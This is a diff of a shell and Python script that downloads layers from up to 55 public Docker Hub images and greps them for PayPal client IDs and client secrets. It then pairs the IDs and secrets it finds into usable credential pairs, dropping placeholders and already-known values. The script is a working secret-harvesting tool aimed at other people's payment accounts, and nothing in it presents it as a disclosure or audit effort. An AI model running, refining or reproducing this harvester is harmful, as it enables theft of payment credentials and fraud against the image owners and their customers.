@@ -41,18 +41,19 @@ try: print(json.load(sys.stdin).get('config',{}).get('digest',''))
 except Exception: print('')")
   tag=$(echo "$repo" | tr / _)
   [ -n "$cfgd" ] && curl -s -m 25 -H "Authorization: Bearer $tok" "https://registry-1.docker.io/v2/$repo/blobs/$cfgd" > "c-$tag.json"
-  mkdir -p "l-$tag"
   for ld in $(echo "$man" | python3 -c "import json,sys
 try: d=json.load(sys.stdin)
 except Exception: sys.exit()
-for l in d.get('layers',[])[:6]:
-    if l.get('size',0)<60000000: print(l['digest'])"); do
-    curl -s -m 90 -H "Authorization: Bearer $tok" "https://registry-1.docker.io/v2/$repo/blobs/$ld" 2>/dev/null | tar xz -C "l-$tag" 2>/dev/null
+for l in d.get('layers',[])[:8]:
+    if l.get('size',0)<40000000: print(l['digest'])"); do
+    curl -s -m 60 -H "Authorization: Bearer $tok" "https://registry-1.docker.io/v2/$repo/blobs/$ld" 2>/dev/null \
+      | tar xzO 2>/dev/null | grep -a -i -E 'PAYPAL_CLIENT|PAYPAL_SECRET|paypal_client|client_secret|clientSecret|PAYPAL_MODE' | head -c 500000 >> raw.txt
+    echo "### $repo" >> raw.txt
   done
 }
 i=0
 while read -r r; do i=$((i+1)); [ $i -gt 55 ] && break; grab "$r"; done < dkl.txt
-say "docker done cfgs=$(ls c-*.json 2>/dev/null|wc -l) files=$(find . -type f|wc -l)"
+say "docker done cfgs=$(ls c-*.json 2>/dev/null|wc -l) rawlines=$(wc -l < raw.txt 2>/dev/null)"
 
 python3 - <<'PY' > pairs.txt
 import os,re
@@ -64,6 +65,26 @@ try:
         if l.strip(): known.add(l.strip()[:14])
 except Exception: pass
 out={}
+try: s0=open('raw.txt',encoding='utf-8',errors='ignore').read()
+except Exception: s0=''
+# block-split by image marker; pairs only inside same block
+blocks=s0.split('### ')
+for blk in blocks:
+    pass
+def scan(s,p):
+    ids=set(); ses=set()
+    for i in pid.findall(s):
+        if '.' in i or i.lower() in ('client_id','clientid','yourid','paypal_client_id'): continue
+        ids.add(i)
+    for z in pse.findall(s):
+        if z.lower() in ('client_secret','clientsecret','your_secret','secret'): continue
+        ses.add(z)
+    if ids and ses:
+        for a in ids:
+            for b2 in ses:
+                out.setdefault((a,b2), p)
+for blk in blocks:
+    scan(blk,'raw')
 for root,d,fs in os.walk('.'):
     for f in fs:
         p=os.path.join(root,f)
